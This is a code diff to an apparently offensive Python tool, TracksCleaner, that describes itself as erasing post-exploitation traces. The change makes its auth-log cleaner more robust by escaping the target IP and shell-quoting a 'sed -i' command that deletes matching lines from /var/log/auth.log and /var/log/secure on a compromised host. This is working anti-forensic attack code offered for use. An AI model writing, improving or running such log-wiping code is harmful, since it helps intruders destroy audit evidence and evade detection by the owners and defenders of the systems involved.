@@ -6,6 +6,8 @@ Description : Effacement des traces post-exploitation — logs système, histori
 """
 
 import datetime
+import re
+import shlex
 from typing import Dict, List, Any
 
 try:
@@ -75,10 +77,16 @@ class TracksCleaner:
     # ── Linux : auth.log / secure ────────────────────────────────────────────
     def _clean_auth_logs(self):
         targets = ["/var/log/auth.log", "/var/log/secure"]
+        ip = self.session.target or ""
+        if not ip or ip in ("localhost", "127.0.0.1"):
+            return
+        # Échappe les métacaractères regex (points dans les IP, etc.)
+        ip_re = re.escape(ip)
+        # Délimiteur '#' à la place de '/' pour ne pas casser sed si jamais
+        # la valeur contient un slash, et on quote l'argument complet pour le shell.
+        sed_expr = shlex.quote(f"\\#{ip_re}#d")
         for t in targets:
-            # Supprimer lignes contenant notre IP
-            ip = self.session.target
-            cmd = f"sed -i '/{ip}/d' {t} 2>/dev/null && echo OK"
+            cmd = f"sed -i {sed_expr} {t} 2>/dev/null && echo OK"
             out, _ = self.session.exec(cmd)
             self._record(
                 action="sed_auth_log",
